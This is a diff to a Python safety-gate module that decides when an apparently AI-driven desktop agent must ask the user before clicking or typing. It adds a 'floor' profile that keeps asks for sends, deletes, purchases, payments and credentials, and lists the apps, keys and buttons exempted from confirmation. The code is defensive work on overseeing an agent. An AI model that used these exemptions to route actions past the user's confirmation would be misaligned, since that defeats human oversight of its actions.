@@ -2554,6 +3529,21 @@ BREAK_UNREAD = (
 )
 
 
+def _break_answerable(focus: dict, app: str | None) -> bool:
+    """A focus read that may answer BREAK_UNREAD: a native multi-line text
+    area (AXTextArea, never web content, a document role, a combo box or a
+    search field) in a document app (DOCUMENT_APPS: Notes, TextEdit, Pages
+    ...; never a browser, mail or chat app), not secure, and nothing around
+    it reads like a chat or a terminal. Enter sends in many web chat and
+    comment boxes and in messaging apps, so the floor there never depends on
+    a read role."""
+    if str(focus.get("role") or "") != "AXTextArea" or focus.get("secure"):
+        return False
+    if (app or "").lower() not in DOCUMENT_APPS:
+        return False
+    return editor_text_area(focus, app)
+
+
 def _breaks_then_goes_on(text: str) -> bool:
     """A line break followed by more than line breaks."""
     for i, ch in enumerate(text):
@@ -2564,15 +3554,18 @@ def _breaks_then_goes_on(text: str) -> bool:
 
 def lands_blind(cmd: Command) -> bool:
     """A line that lands on something the brain names from the screen: a
-    pixel click, double click or drag, holding or releasing the mouse, and
-    Space or Return (pressed, held or typed) on whatever has focus. Element
-    lines carry their element; a scroll, a move or a shortcut presses
-    nothing."""
+    pixel click, double click or drag, holding or releasing the mouse, Space
+    or Return (pressed or held) on whatever has focus, and any typed text
+    there: one word with no space still lands in a field the gate cannot
+    name, which may be a password field (public #3208). Element lines carry
+    their element; a scroll, a move or a shortcut presses nothing."""
     v, a = cmd.verb, cmd.args
     if v in ("click", "double", "drag"):
         return True
     if v in ("hold", "release") and a.get("key") in ("mouse", "all"):
         return True
+    if v in TEXT_VERBS:
+        return command_element(cmd) is None
     return presses_focus(cmd) and command_element(cmd) is None
 
 
@@ -2634,6 +3627,21 @@ class Verdict:
     # The user said yes to this line (finalize). Sent to the client as
     # `confirmed`: a client types into a password field only with it.
     confirmed: bool = False
+    # Public #3172: where the keys of this line will go, `App, window title`,
+    # shown in the terminal prompt so the yes is for that window. Set only
+    # for a line bound to its planned window; "" keeps the prompt as it was.
+    into: str = ""
+
+
+# The longest window title the prompt shows (titles can hold private text).
+PROMPT_TITLE_CHARS = 60
+
+
+def prompt_label(text: str, limit: int = PROMPT_TITLE_CHARS) -> str:
+    """A name or window title as the prompt shows it: printable characters
+    only, whitespace runs as one space, cut to `limit` with an ellipsis."""
+    clean = " ".join("".join(ch if ch.isprintable() else " " for ch in text or "").split())
+    return clean if len(clean) <= limit else clean[: limit - 1].rstrip() + "…"
 
 
 def normalized_score(a: Answer, levels: int) -> float | None:
@@ -2665,6 +3673,551 @@ def risk_answer(answers, name: str) -> Answer | None:
     return None
 
 
+# --------------------------------------------------------------- gate profiles
+# Config.gate_profile. "main" is every ask documented in docs/safety.md.
+# "floor" (the product rule of 15 Dec 2026: Freefall asks only for sends,
+# deletes, purchases, payments and credentials) keeps those asks as main
+# decides them and drops the ones the ask budget of 27 Dec 2026 measured as
+# preventing no harm: a blind click, unknown focus, a line break, Return in a
+# text field, a close the task asked for, and the risk score. The risk
+# decider is not called. Deny rules, system and permission refusals, the
+# shell-text asks and every focus guard (dispatch keys_elsewhere, the
+# client's focus re-read) stay.
+GATE_MAIN = "main"
+GATE_FLOOR = "floor"
+FLOOR_BACKEND = "floor profile"
+FLOOR_ALLOW = "floor profile: not a send, delete, purchase, payment or credential"
+# A sign-in or payment press in a task that asks for neither
+# (SafetyGate._floor_refuses_unasked): refused, the planner reads why and
+# plans on; the task does not stop on it (the brain's deny handling).
+FLOOR_UNASKED_NOTE = "the task does not ask to sign in or pay; skip it"
+FLOOR_UNASKED = f"refused: {FLOOR_UNASKED_NOTE}"
+
+
+def floor_unasked(reason: object) -> bool:
+    """Is this verdict reason the floor refusal of an unasked sign-in or payment?"""
+    return isinstance(reason, str) and reason.startswith(FLOOR_UNASKED)
+
+
+# A task's own words that sign in, buy, pay, donate or subscribe: a press of
+# that kind then asks the user instead of being refused. Wide on purpose (an
+# account, a plan, an order): a word here only keeps the ask.
+_TASK_SIGNS_OR_PAYS = re.compile(
+    r"\b(?:sign(?:ing|s|ed)?[- ]?(?:in|on|up)|log(?:ging|s|ged)?[- ]?(?:in|on)|login|logon|signin|signup|"
+    r"register|account|password|passcode|credential|authenticat|two[- ]factor|2fa|"
+    r"buy|bought|purchas|pay|paid|payment|checkout|check out|cart|order|donat|subscri|membership|premium|"
+    r"upgrade|trial|plan|book|reserv|rent|tip|ticket|invoice|bill|wallet|card|"
+    r"connexion|connect|anmeld|einlogg|iniciar sesi|acceder|accedi|"
+    r"acheter|payer|kaufen|bezahlen|comprar|pagar|acquista|paga|abonn|suscri)\w*",
+    re.I,
+)
+# Buttons that book, order or reserve on their own name, which main's
+# always_ask misses as a whole name ("Book", "Book a table", "Order",
+# "Confirm reservation"); "Book now", "Reserve" and "Place order" it already
+# catches. Whole names only: Bookmarks, Order by date and Book Club are not.
+_FLOOR_BOOKS = re.compile(
+    r"(?:book(?:\s+(?:now|it|this|that|a|an|the|my|your|our|room|rooms|table|seats?|tickets?|appointment|"
+    r"flights?|hotel|stay|trip|class|session|slot)\b.*)?|order(?:\s+now)?|reserve\b.*|"
+    r"confirm\s+(?:and\s+)?(?:reservation|booking|order|purchase|payment)\b.*)"
+    r"\s*[.!…:→›»>]*",
+    re.I,
+)
+# Invitations are sends: an Invite button, and Return in an invitees field
+# (Calendar's "Add Invitees" sends the invitation to the people it names).
+_FLOOR_INVITES = re.compile(r"\binvit(?:e|es|ed|ing|ation|ations|ee|ees)\b", re.I)
+# A field where Return sends what was typed: a chat or message composer, a
+# reply or comment box, or an invitees field.
+_FLOOR_COMPOSER = re.compile(
+    r"\b(?:message|messages|imessage|reply|comment|comments|chat|post|tweet|compose|composer|send|"
+    r"invit(?:e|es|ee|ees|ation|ations)|"
+    # The same in the languages of the offline check.
+    r"nachricht|nachrichten|antwort|kommentar|mensaje|mensajes|mensagem|mensagens|messaggio|messaggi|"
+    r"commentaire|réponse|comentario|comentário|commento|risposta|сообщение|ответ)\b"
+    r"|メッセージ|消息|留言|메시지|رسالة|संदेश",
+    re.I,
+)
+# Chat apps (macOS bundle ids, lowercase): Return in any of their text
+# inputs sends the message. Mail is not here: Return in a mail body starts a
+# new line, and Mail's send keys (Cmd+Shift+D) ask as a combo.
+FLOOR_CHAT_APPS = frozenset(
+    {
+        "com.apple.mobilesms",
+        "com.tinyspeck.slackmacgap",
+        "com.hnc.discord",
+        "net.whatsapp.whatsapp",
+        "desktop.whatsapp",
+        "ru.keepcoder.telegram",
+        "org.telegram.desktop",
+        "com.microsoft.teams",
+        "com.microsoft.teams2",
+        "com.facebook.archon",
+        "org.whispersystems.signal-desktop",
+        "com.tencent.xinwechat",
+        "jp.naver.line.mac",
+        "com.viber.osx",
+        "com.kakao.kakaotalkmac",
+        "us.zoom.xos",
+        "cisco-systems.spark",
+        "com.webex.meetingmanager",
+        "im.riot.app",
+        "mattermost.desktop",
+        "com.skype.skype",
+        "com.automattic.beeper.desktop",
+        "com.beeper.beeper-desktop",
+        "chat.rocket",
+        "org.zulip.zulip-electron",
+        "com.wire.wireosx",
+        "ch.threema.threema-desktop",
+        "com.electron.ferdium",
+        "com.salesforce.rambox",
+        "com.rambox.app",
+    }
+)
+# A task that sends, deletes, buys, pays, books or signs in (on top of the
+# risk words of decide/local.py and the always-ask names): there a line the
+# gate cannot name still asks under the floor profile.
+_FLOOR_TASK = re.compile(
+    r"\b(?:invit\w*|book(?:s|ing|ed)?|reserv\w*|order(?:s|ing)?|subscrib\w*|check\s*out|donat\w*|"
+    r"sign(?:s|ing)?[\s-]*up|register(?:s|ing)?|respond(?:s|ing)?|answer(?:s|ing)?|messag\w*|chat\w*)\b|"
+    # "Say hi in the server", "say thanks to Bob": a message.
+    r"\bsay\s+[^.]{1,40}?\s(?:in|to)\s",
+    re.I,
+)
+# Where the task ends in an assess context: the brain's recent lines, or
+# (in a planner context replayed offline) the task list or the screen.
+_CONTEXT_AFTER_TASK = re.compile(r"\n(?:Recent:|Tasks:|Screenshot:|Elements of )")
+# "Who sent it", "the email Bob sent": a past send asks for nothing.
+_PAST_SENT = re.compile(r"\bsent\b", re.I)
+UNKNOWN_IN_FLOOR_TASK = "nothing names what this line lands on, and the task sends, deletes, buys, pays or signs in"
+UNKNOWN_UNTASKED = "the target is unknown and a direct command has no task to check it against"
+# Words of a task that only sends (a message, a reply, a form): there a press
+# nobody can name asks once something was typed, the press that may send it.
+_FLOOR_SEND_WORDS = re.compile(
+    r"\b(?:send|sends|sending|sent|resend\w*|repl(?:y|ies|ying|ied)|forward\w*|submit\w*|post(?:s|ing|ed)?|"
+    r"publish\w*|tweet\w*|invit\w*|answer\w*|respond\w*|messag\w*|chat\w*|e-?mails?|mail)\b|"
+    r"\bsay\s+[^.]{1,40}?\s(?:in|to)\s",
+    re.I,
+)
+# Quit and close shortcuts by what they close, most keys first: Cmd+W closes
+# a tab in a browser and the window elsewhere.
+_CLOSE_KINDS = (
+    ({"cmd", "option", "w"}, "windows"),
+    ({"cmd", "shift", "w"}, "window"),
+    ({"control", "shift", "w"}, "window"),
+    ({"cmd", "w"}, "tab"),
+    ({"control", "w"}, "tab"),
+    ({"control", "f4"}, "tab"),
+    ({"option", "f4"}, "window-or-app"),
+    ({"cmd", "q"}, "app"),
+    ({"control", "q"}, "app"),
+)
+_QUIT_WORD = re.compile(r"\b(?:quit|exit|beenden|quitter|salir|sair|esci)\b", re.I)
+_CLOSE_WORD = re.compile(rf"\b{_CLOSE_VERB}\b", re.I)
+_TAB_WORD = re.compile(rf"\b{_CLOSE_TAB}\b", re.I)
+_WINDOW_WORD = re.compile(rf"\b{_CLOSE_WINDOW}\b", re.I)
+_MANY_CLOSES = re.compile(
+    r"\b(?:all|every|both|tabs|windows|tous|toutes|onglets|fen[eê]tres|alle|todas|todos|pesta[nñ]as|ventanas)\b", re.I
+)
+
+
+def floor_drops(v: Verdict) -> bool:
+    """A rule ask (rule_check) the floor profile drops: multiline text, and
+    quit or close shortcuts (the floor profile checks those itself against
+    the task, SafetyGate._floor_close). Every other rule ask stays."""
+    return v.action == "confirm" and (v.reason == MULTILINE_REASON or v.reason.startswith(CLOSE_REASON))
+
+
+def floor_task(task: str) -> bool:
+    """The user's own request sends, deletes, buys, pays, books or signs in."""
+    task = _PAST_SENT.sub(" ", task or "")
+    return bool(task.strip()) and bool(risky(task) or always_ask_category(task) or _FLOOR_TASK.search(task))
+
+
+def floor_task_kind(task: str) -> str:
+    """The kind of the request: commit when it deletes, buys, pays, books
+    or signs in; send when it only sends (a message, a reply, an
+    invitation, a form); "" otherwise."""
+    if not floor_task(task):
+        return ""
+    return "commit" if floor_task(_FLOOR_SEND_WORDS.sub(" ", task)) else "send"
+
+
+def close_kind(keys: set[str]) -> str:
+    """What a quit or close chord closes, or "" for no such chord."""
+    return next((kind for combo, kind in _CLOSE_KINDS if combo <= keys), "")
+
+
+def task_asks_close(task: str, kind: str) -> bool:
+    """The request asks to close what the shortcut closes: a tab or window
+    for Cmd+W, a window for Cmd+Shift+W, all windows for Cmd+Option+W, the
+    app for Cmd+Q. "Close Safari" (no tab or window named) asks for any of
+    them; "quit" or "exit" for the app."""
+    if not task or not kind:
+        return False
+    close, quits = bool(_CLOSE_WORD.search(task)), bool(_QUIT_WORD.search(task))
+    tab, window = bool(_TAB_WORD.search(task)), bool(_WINDOW_WORD.search(task))
+    app = quits or (close and not tab and not window)
+    if kind == "tab":
+        return close and (tab or window) or app
+    if kind == "window":
+        return close and window or app
+    if kind == "windows":
+        return close and window and bool(_MANY_CLOSES.search(task)) or app
+    if kind == "window-or-app":
+        return close and window or app
+    return app
+
+
+# Apps a close request may name, by the words it names them with, and the
+# identifiers the gate sees for them (macOS bundle ids, Windows exe names,
+# display names), lowercase (task_names_other_app). Distinct app names only:
+# common words (Mail, Notes, Preview, Messages, Word) are left out.
+_CHROME_IDS = frozenset(
+    {"com.google.chrome", "com.google.chrome.canary", "com.google.chrome.beta", "google chrome", "chrome", "chrome.exe"}
+)
+_EDGE_IDS = frozenset({"com.microsoft.edgemac", "microsoft edge", "msedge", "msedge.exe"})
+_VSCODE_IDS = frozenset({"com.microsoft.vscode", "visual studio code", "code", "code.exe"})
+_TASK_APP_IDS: dict[str, frozenset[str]] = {
+    "safari": frozenset({"com.apple.safari", "safari"}),
+    "chrome": _CHROME_IDS,
+    "google chrome": _CHROME_IDS,
+    "firefox": frozenset({"org.mozilla.firefox", "firefox", "firefox.exe"}),
+    "edge": _EDGE_IDS,
+    "microsoft edge": _EDGE_IDS,
+    "brave": frozenset({"com.brave.browser", "brave browser", "brave", "brave.exe"}),
+    "opera": frozenset({"com.operasoftware.opera", "opera", "opera.exe"}),
+    "vivaldi": frozenset({"com.vivaldi.vivaldi", "vivaldi", "vivaldi.exe"}),
+    "finder": frozenset({"com.apple.finder", "finder"}),
+    "textedit": frozenset({"com.apple.textedit", "textedit"}),
+    "terminal": frozenset({"com.apple.terminal", "terminal"}),
+    "iterm": frozenset({"com.googlecode.iterm2", "iterm2", "iterm"}),
+    "xcode": frozenset({"com.apple.dt.xcode", "xcode"}),
+    "vs code": _VSCODE_IDS,
+    "vscode": _VSCODE_IDS,
+    "visual studio code": _VSCODE_IDS,
+    "slack": frozenset({"com.tinyspeck.slackmacgap", "slack", "slack.exe"}),
+    "discord": frozenset({"com.hnc.discord", "discord", "discord.exe"}),
+    "spotify": frozenset({"com.spotify.client", "spotify", "spotify.exe"}),
+    "notepad": frozenset({"notepad", "notepad.exe"}),
+    "file explorer": frozenset({"explorer", "explorer.exe", "file explorer"}),
+}
+_TASK_APP_WORD = re.compile(
+    r"\b(" + "|".join(re.escape(w) for w in sorted(_TASK_APP_IDS, key=len, reverse=True)) + r")\b", re.I
+)
+
+
+def task_names_other_app(task: str, app: str | None) -> str:
+    """The app the request names, when it names apps (_TASK_APP_IDS) and the
+    app in front is none of them, else "". A close shortcut then asks
+    (SafetyGate._floor_close): "close the Safari tabs" with Chrome in front
+    would close Chrome's tab. With no app known in front, "" (the close
+    rule as built)."""
+    low = (app or "").strip().lower()
+    if not task or not low:
+        return ""
+    named = [m.group(1) for m in _TASK_APP_WORD.finditer(task)]
+    if not named or any(low in _TASK_APP_IDS[n.lower()] for n in named):
+        return ""
+    return named[0]
+
+
+# Keys that keep typing in the address bar: editing and moving in its text,
+# select all and paste.
+_BAR_KEEP_KEYS = frozenset({"left", "right", "up", "down", "home", "end", "delete", "forwarddelete", "shift", "space"})
+_BAR_KEEP_CHORDS = [{"cmd", "a"}, {"cmd", "v"}, {"control", "a"}, {"control", "v"}]
+
+
+# Browsers by macOS bundle id (lowercase), on top of CLOSE_TAB_BROWSERS.
+_FLOOR_BROWSER_IDS = frozenset(
+    {
+        "com.google.chrome.canary",
+        "com.google.chrome.beta",
+        "com.microsoft.edgemac.beta",
+        "com.microsoft.edgemac.dev",
+        "org.mozilla.firefoxdeveloperedition",
+        "org.mozilla.nightly",
+        "org.chromium.chromium",
+        "com.vivaldi.vivaldi",
+        "com.operasoftware.opera",
+        "com.apple.safaritechnologypreview",
+        "app.zen-browser.zen",
+        "org.torproject.torbrowser",
+        "com.kagi.kagimacos",
+        "com.duckduckgo.macos.browser",
+        "company.thebrowser.dia",
+        "ai.perplexity.comet",
+        "com.brave.browser.beta",
+        "com.brave.browser.nightly",
+        "com.microsoft.edgemac.canary",
+        "com.operasoftware.operagx",
+        "com.operasoftware.operanext",
+        "net.waterfox.waterfox",
+        "io.gitlab.librewolf-community",
+        "io.gitlab.librewolf-community.librewolf",
+        "com.naver.whale",
+        "ru.yandex.desktop.yandex-browser",
+        "net.mullvad.mullvadbrowser",
+        "com.sigmaos.sigmaos.macos",
+        "one.ablaze.floorp",
+        "com.vivaldi.vivaldi.snapshot",
+    }
+)
+# A web app saved from a browser runs under its own bundle id below the
+# browser's: com.google.Chrome.app.<id>, com.microsoft.edgemac.app.<id>,
+# com.brave.Browser.app.<id>, com.apple.Safari.WebApp.<id>.
+_WEB_APP_ID = re.compile(r"^(.+?)\.(?:app|webapp)\.[^.]+$")
+
+
+def _browser_id(app: str) -> bool:
+    low = app.strip().lower()
+    if low in CLOSE_TAB_BROWSERS or low in _FLOOR_BROWSER_IDS:
+        return True
+    from ..instant import is_browser  # lazily: instant imports the action layer
+
+    return is_browser(app)
+
+
+def floor_web_app(app: str | None) -> bool:
+    """`app` is a web app a browser saved (its bundle id sits below the
+    browser's): a page in its own window, with no address bar."""
+    if not isinstance(app, str) or not app.strip():
+        return False
+    m = _WEB_APP_ID.match(app.strip().lower())
+    return m is not None and _browser_id(m.group(1))
+
+
+# macOS apps where Return with nothing naming the focus cannot send or
+# submit anything, so under the floor profile it runs without asking: a
+# new line, a rename, opening a file, a local event (Calendar's Quick
+# Event), a setting. Every other app asks, including any app not known,
+# a browser outside the address-bar exemption, and an Electron or
+# web-view app (the client's table never lists a web page, AXWebArea, so
+# the gate cannot tell one from a native app).
+FLOOR_RETURN_SAFE_APPS = frozenset(
+    {
+        "com.apple.notes",
+        "com.apple.textedit",
+        "com.apple.iwork.pages",
+        "com.apple.iwork.numbers",
+        "com.apple.iwork.keynote",
+        "com.apple.finder",
+        "com.apple.reminders",
+        "com.apple.stickies",
+        "com.apple.preview",
+        "com.apple.ical",
+        "com.apple.systempreferences",
+    }
+)
+
+
+# A navigation arrow named like the Forward that sends mail: Safari's "Go
+# forward", Finder's "forward", an editor's "Go Forward (shortcut)". Read only by
+# the unknown-focus screen check.
+_NAV_FORWARD = re.compile(r"^\s*(?:go\s+)?forward\s*(?:\([^)]*\))?\s*$", re.IGNORECASE)
+# Cmd chords that may bring another app forward (or hide or close this one).
+_APP_SWITCH_KEYS = frozenset({"tab", "space", "`", "h", "m", "q", "w", "o", "down"})
+# Services shortcuts that can hand the selection to another app (a Terminal
+# window at the folder, a search in Terminal's man pages).
+_SERVICE_CHORDS = ({"cmd", "shift", "a"}, {"cmd", "shift", "l"})
+# A Back arrow next to a Forward one marks navigation (_nav_forward).
+_NAV_BACK = re.compile(r"^\s*(?:go\s+)?back\s*(?:\([^)]*\))?\s*$", re.IGNORECASE)
+# A browser page of a chat or mail site, where Forward forwards a message
+# and Return may send: chat and mail sites, web mail (Proton, Fastmail,
+# Yahoo, iCloud, Zoho) and chatbot sites, named in an element, an address
+# bar URL or a window title.
+_WEB_CHAT_MAIL = re.compile(
+    r"\b(?:gmail|outlook|slack|teams|discord|whatsapp|mail\.google|messenger|telegram"
+    r"|proton\.me|protonmail|proton mail|fastmail|mail\.yahoo|yahoo mail|icloud\.com/mail|icloud mail"
+    r"|mail\.zoho|zoho mail|zohomail"
+    r"|chatgpt|chat\.openai|claude\.ai|gemini\.google|perplexity|copilot\.microsoft|poe\.com|character\.ai"
+    r"|chat\.deepseek|grok\.com|chat\.mistral|chat\.qwen|huggingface\.co/chat)\b",
+    re.IGNORECASE,
+)
+WEB_CHAT_MAIL = _WEB_CHAT_MAIL  # the brain's floor click check (loop.py _floor_send_page)
+send_screen = _send_screen  # the same check's send buttons
+
+
+def clickable(el: dict) -> bool:
+    """An element a click may press: every element whose names count as a
+    press (_kind), and links (the brain's floor click check)."""
+    return isinstance(el, dict) and (_kind(el) == "press" or element_role(el) == "link")
+
+
+# Mail apps, where Forward forwards a message (with FLOOR_CHAT_APPS).
+_MAIL_APPS = frozenset({"com.apple.mail", "com.microsoft.outlook", "outlook.exe", "olk.exe"})
+
+
+_NAV_ARROW_ROLES = ("button", "AXButton", "menubutton", "AXMenuButton")
+
+
+def _nav_forward(el: dict, screen: Sequence[dict], app: str | None) -> bool:
+    """`el` is a navigation Forward arrow, which sends nothing: named
+    Forward or Go Forward (_NAV_FORWARD), with a control named Back or Go
+    Back also on the screen (not "Back to top"), in an app known to
+    navigate: a browser whose page names no chat or mail site (in a name,
+    a value such as the address bar URL, or a window title), an app on
+    FLOOR_RETURN_SAFE_APPS, or a code editor. Never in an unknown app (the
+    brain loses the app after a button press), nor in a chat or mail app,
+    where Forward forwards a message.
+
+    Lead ruling (settings-002): "In an app known to navigate (a browser with
+    no chat or mail site in view, a FLOOR_RETURN_SAFE app, or a code
+    editor), a control named Forward or Go Forward whose role is button,
+    AXButton, menubutton or AXMenuButton, with a Back or Go Back control of
+    one of those roles on the same screen, is navigation and not a forward
+    of a message. Forward still asks in mail and chat apps, in unknown apps,
+    with no Back on the screen, and on a mail or chat site in a browser."
+    macOS 26 System Settings reports its toolbar arrows as AXMenuButton."""
+    if not _NAV_FORWARD.match(str(el.get("title") or "")) or element_role(el) not in _NAV_ARROW_ROLES:
+        return False
+    low = (app or "").strip().lower()
+    if not low or low in FLOOR_CHAT_APPS or low in _MAIL_APPS:
+        return False
+    buttons = [e for e in screen if isinstance(e, dict) and element_role(e) in _NAV_ARROW_ROLES]
+    if floor_bar_browser(app):
+        # Element names, and values (the address bar holds the page URL:
+        # app.slack.com, mail.google.com), and a window title when the
+        # table has one: a site names itself in any of them.
+        texts = [str(e.get(key) or "") for e in screen if isinstance(e, dict) for key in ("title", "value", "window")]
+        if any(_WEB_CHAT_MAIL.search(t) for t in texts):
+            return False
+    elif not (floor_return_safe(app) or low in CODE_EDITOR_APPS):
+        return False
+    return any(_NAV_BACK.match(str(e.get("title") or "")) for e in buttons)
+
+
+def _nav_forward_only(el: dict, screen: Sequence[dict], app: str | None) -> bool:
+    """`el` is a navigation Forward arrow (_nav_forward) and its title is the
+    only risky thing about it: no other name (help "Forward this message")
+    and no dialog around it is risky."""
+    if not _nav_forward(el, screen, app):
+        return False
+    title = str(el.get("title") or "").strip()
+    dialog = element_dialog(el)
+    return not (any(risky(n) for n in element_names(el) if n != title) or dialog and risky(dialog))
+
+
+# A name that is only the word Format: the text-style menu in a compose or
+# editor toolbar (Mail's "Format" button), not a disk format (_text_format_button).
+_FORMAT_ONLY = re.compile(r"\s*format\s*", re.IGNORECASE)
+# Text-editing apps whose Format button styles text (macOS bundle ids, lower
+# case): Mail, Notes, TextEdit, Pages, Outlook and Word.
+FORMAT_TEXT_APPS = frozenset(
+    {
+        "com.apple.mail",
+        "com.apple.notes",
+        "com.apple.textedit",
+        "com.apple.iwork.pages",
+        "com.microsoft.outlook",
+        "com.microsoft.word",
+    }
+)
+
+
+def _text_format_button(el: dict, app: str | None) -> bool:
+    """`el` is a toolbar Format button, which styles text and sends
+    nothing: in a text-editing app on FORMAT_TEXT_APPS, outside any dialog,
+    and every risky name it has is the word Format alone (_FORMAT_ONLY).
+    "Format" is a risk word for a disk format; Mail's compose window shows a
+    Format button next to Send. Any other app (Disk Utility, a third-party
+    disk tool) or an unknown one keeps asking as on main. The caller limits
+    it to macOS and to the unknown-focus press scan."""
+    if (app or "").strip().lower() not in FORMAT_TEXT_APPS or element_dialog(el):
+        return False
+    names = [n for n in element_names(el) if risky(n)]
+    return bool(names) and all(_FORMAT_ONLY.fullmatch(n) for n in names)
+
+
+# Calculator's +/- key, whose name reads as a signature ("Sign").
+_CHANGE_SIGN = re.compile(r"\s*change\s+sign\s*", re.IGNORECASE)
+CALCULATOR_APPS = frozenset({"com.apple.calculator"})
+
+
+def _calculator_sign_key(el: object, app: str | None) -> bool:
+    """`el` is Calculator's Change Sign key (+/-), which flips a number's
+    sign and signs nothing: in Calculator (CALCULATOR_APPS), a button outside
+    any dialog, and every name it has (title, label, help, id) is "Change
+    Sign" alone. Never in an unknown app or another app."""
+    if not isinstance(el, dict) or (app or "").strip().lower() not in CALCULATOR_APPS:
+        return False
+    if element_dialog(el) or element_role(el) not in ("button", "AXButton"):
+        return False
+    names = element_names(el)
+    return bool(names) and all(_CHANGE_SIGN.fullmatch(n) for n in names)
+
+
+def floor_return_safe(app: str | None) -> bool:
+    """`app` (a macOS bundle id) is on FLOOR_RETURN_SAFE_APPS."""
+    return isinstance(app, str) and app.strip().lower() in FLOOR_RETURN_SAFE_APPS
+
+
+def floor_bar_browser(app: str | None) -> bool:
+    """`app` is a browser with an address bar: a known browser, not a web
+    app or another app that only shows a web page."""
+    return isinstance(app, str) and bool(app.strip()) and _browser_id(app) and not floor_web_app(app)
+
+
+# A Windows window title that reads as a shell prompt: user@host: (WSL,
+# SSH), PS C:\ (PowerShell), or one that ends in $, # or > (cmd's C:\>).
+_SHELL_TITLE = re.compile(r"[\w.-]+@[\w.-]+:|\bPS [A-Za-z]:\\|[$#>]\s*$")
+
+
+def shell_prompt_title(title: object) -> bool:
+    """A window title that looks like a shell prompt (_SHELL_TITLE)."""
+    return isinstance(title, str) and bool(_SHELL_TITLE.search(title.strip()))
+
+
+def floor_books(el: object) -> bool:
+    """A button, link or menu item whose own whole name books, orders or
+    reserves (_FLOOR_BOOKS). Text fields, cells and labels never do."""
+    if not isinstance(el, dict) or _kind(el) in ("field", "cell", "text"):
+        return False
+    return any(_FLOOR_BOOKS.fullmatch(n.strip()) for n in element_names(el))
+
+
+def floor_invites(el: object) -> bool:
+    """A button, link or menu item named for sending an invitation."""
+    if not isinstance(el, dict) or _kind(el) in ("field", "cell", "text"):
+        return False
+    return any(_FLOOR_INVITES.search(n.replace("_", " ")) for n in element_names(el))
+
+
+def floor_composer(el: object, app: str | None) -> bool:
+    """A text input where Return sends: one in a chat app (FLOOR_CHAT_APPS),
+    or one whose name or surroundings read like a composer or an invitees
+    field. Never a search or address field."""
+    if not isinstance(el, dict) or str(el.get("role") or "") not in TEXT_INPUT_ROLES:
+        return False
+    if search_or_address_field(el, need_chrome=True):
+        return False
+    if (app or "").lower() in FLOOR_CHAT_APPS:
+        return True
+    # The client's focus context of a filter box is its own popup's rows, the
+    # values it filters ("chat-cloud-agent" in GitHub's "Filter labels"),
+    # not what is around it. The server hands that context to the gate as
+    # the focus element's `dialog` (dispatch._report_element), so for a filter
+    # box the focus report or read names, its dialog does not count either;
+    # a table row's dialog, ancestor and layer still do.
+    if _filter_field(el):
+        drop = {"context", "dialog"} if el.get(REPORTED_FOCUS) else {"context"}
+        el = {k: v for k, v in el.items() if k not in drop}
+    return any(_FLOOR_COMPOSER.search(n.replace("_", " ")) for n in element_surroundings(el))
+
+
+# A filter box's own name: "Filter labels", "Filter by name" (_filter_field).
+_FILTER_NAME = re.compile(r"^\s*filter\b", re.I)
+
+
+def _filter_field(el: dict) -> bool:
+    """A combo box or search field whose own name or placeholder starts with
+    "Filter" and whose own names read like no composer (floor_composer):
+    "Filter messages" still counts by its own name."""
+    if str(el.get("role") or "") not in _SEARCH_BOX_ROLES:
+        return False
+    names = element_names(el)
+    return any(_FILTER_NAME.match(n) for n in names) and not any(_FLOOR_COMPOSER.search(n) for n in names)
+
+
 class SafetyGate:
     def __init__(
         self,
@@ -2679,7 +4232,46 @@ class SafetyGate:
         confirmations: bool = True,
         platform: str | None = None,
         fast_path: bool = True,
+        profile: str = GATE_MAIN,
     ):
+        if profile not in (GATE_MAIN, GATE_FLOOR):
+            raise ValueError(f"unknown gate profile {profile!r}")
+        # Which asks this gate keeps (Config.gate_profile, the module notes
+        # above GATE_MAIN): "floor" runs _assess_floor and _ordered_floor.
+        self.profile = profile
+        # Floor profile: quit and close shortcuts that ran in this task
+        # (_floor_close), and the task text the last assess read.
+        self._floor_closed = 0
+        self._floor_task_text = ""
+        # Floor profile: a line of this task typed text that no Return or
+        # Send press has sent since (_floor_track_unsent): a close shortcut
+        # would throw it away, so it asks (_floor_close).
+        self._floor_unsent = False
+        # An address-bar shortcut ran in this task with no click, Tab or
+        # other focus move since (_floor_track_bar): the keys are in the
+        # browser's address bar. _floor_bar_app is the app that got the
+        # shortcut; a Return counts only in that app. _floor_bar_used holds
+        # the lines assessed under the exemption, read again in command
+        # order (_ordered_floor), since lines are assessed as they stream,
+        # before the ones ahead of them ran.
+        self._floor_bar_keys = False
+        self._floor_bar_app = ""
+        self._floor_bar_used: dict[int, str] = {}
+        # Address-bar shortcuts assessed and not yet finalized: a Return
+        # assessed after one may still be in the address bar by command order.
+        self._floor_bar_pending: set[int] = set()
+        # The same for the browser's find bar (_floor_track_bar): Cmd+F in a
+        # browser this turn, with no click, Tab or other focus move since,
+        # puts the keys in its find bar, where Return finds the next match.
+        self._floor_find_keys = False
+        self._floor_find_app = ""
+        self._floor_find_used: dict[int, str] = {}
+        self._floor_find_pending: set[int] = set()
+        # id(find shortcut line) -> no text entry had the focus before it
+        # (_assess_floor): a page's own Cmd+F in a field (a compose body)
+        # may keep the keys there, so no find-bar record then.
+        self._floor_find_ok: dict[int, bool] = {}
+        self._floor_line_apps: dict[int, str | None] = {}
         self.fast_path = fast_path
         # The user's own request (the task text, never screen or planner
         # text): a lock, sleep, log out, restart, shut down or force quit runs
@@ -2697,6 +4289,11 @@ class SafetyGate:
         # Risk questions asked before their line was written (prefetch_risk):
         # question text -> (frame, task with the decider's answers).
         self._early: dict[str, tuple[Frame | None, asyncio.Future]] = {}
+        # The class of each risk decider failure, in order (decide/failure.py):
+        # the brain logs them, the server tells the user once per session.
+        self.decider_fallbacks: list[str] = []
+        # The class of each refused risk question (a 4xx: the gate asks).
+        self.decider_refusals: list[str] = []
         self.fallback = LocalDecider()
         self.threshold = threshold
         self.timeout_s = timeout_s
@@ -2714,6 +4311,12 @@ class SafetyGate:
         # lines assess let through, by id until finalize, and whether a line
         # of this task typed or pasted anything (then cmd+w asks again).
         self._close_tab_lines: dict[int, Command] = {}
+        # Returns assess found going to an element that runs no unseen line
+        # (runs_line: a list, a button, a search or address field), by id
+        # until finalize: a recall, paste or cursor key before it
+        # (typed_unknown) moved a selection or filled a field there, and
+        # line_check does not ask for it.
+        self._no_line_returns: dict[int, Command] = {}
         self.typed_in_task = False
         # Typed since the last Return (TYPED_LINE_CAP); updated in finalize.
         # The server gives every gate of a session the session's record.
@@ -2741,14 +4344,22 @@ class SafetyGate:
     def typed_overflow(self, value: bool) -> None:
         self.line.overflow = value
 
+    @property
+    def typed_unknown(self) -> bool:
+        return self.line.unknown
+
